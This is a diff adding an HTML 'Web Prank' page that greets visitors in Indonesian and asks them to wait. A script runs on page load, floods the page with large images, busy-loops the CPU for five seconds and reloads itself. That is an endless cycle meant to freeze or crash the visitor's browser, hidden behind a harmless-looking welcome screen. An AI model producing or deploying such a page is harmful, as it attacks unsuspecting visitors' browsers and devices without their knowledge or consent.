@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Web Prank</title>
+<style>
+body {
+  background-color: #000;
+  color: #fff;
+  font-family: Arial, sans-serif;
+  text-align: center;
+  padding: 50px;
+}
+</style>
+</head>
+<body>
+
+<h1>Selamat Datang!</h1>
+<p>Mohon tunggu sebentar...</p>
+
+<script>
+function crashBrowser() {
+  for (let i = 0; i < 100; i++) {
+    setTimeout(function() {
+      let img = document.createElement('img');
+      img.src = 'https://via.placeholder.com/1000x1000';
+      document.body.appendChild(img);
+    }, 1);
+  }
+
+  let startTime = new Date().getTime();
+  while (new Date().getTime() - startTime < 5000) {
+    // Loop ini sengaja dibuat untuk membebani CPU
+  }
+
+  window.location.reload();
+}
+
+window.onload = crashBrowser;
+</script>
+
+</body>
+</html>
